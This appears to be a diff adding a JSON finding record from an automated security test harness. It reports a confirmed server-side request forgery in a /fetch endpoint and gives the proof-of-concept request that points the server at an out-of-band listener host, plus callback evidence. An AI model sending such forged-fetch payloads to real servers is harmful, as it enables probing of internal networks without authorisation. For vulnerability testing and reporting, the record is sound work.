@@ -1,0 +1,41 @@
+{
+  "id": "20261214-063740-2560-002",
+  "class": "ssrf",
+  "title": "Unrestricted URL fetch leads to server-side request forgery",
+  "severity": "high",
+  "cwe": "CWE-918",
+  "location": {
+    "file": "app/app.py",
+    "line": 190
+  },
+  "poc": {
+    "requests": [
+      {
+        "method": "GET",
+        "url": "/fetch?url=http://zt-oob:8081/TOKEN-01"
+      }
+    ],
+    "expect": [
+      "TOKEN-01"
+    ],
+    "notes": "The /fetch endpoint performs an unrestricted HTTP GET to the supplied URL. By providing an out-of-band URL, the server makes a request to the OOB listener, confirming SSRF."
+  },
+  "confirmation": {
+    "verdict": "confirmed",
+    "evidence": [
+      {
+        "kind": "oob",
+        "description": "target called back over http on confirm-time token TOKEN-03 (substituted into the PoC for the agent's token): sink record 3: GET \"/TOKEN-03\" Host \"zt-oob:8081\" from 172.24.0.3",
+        "request": {
+          "method": "GET",
+          "url": "/fetch?url=http://zt-oob:8081/TOKEN-03"
+        }
+      },
+      {
+        "kind": "replay",
+        "description": "reproduced on a freshly reset and re-seeded target, confirmed by the oob oracle"
+      }
+    ]
+  },
+  "specialist": "ssrf"
+}
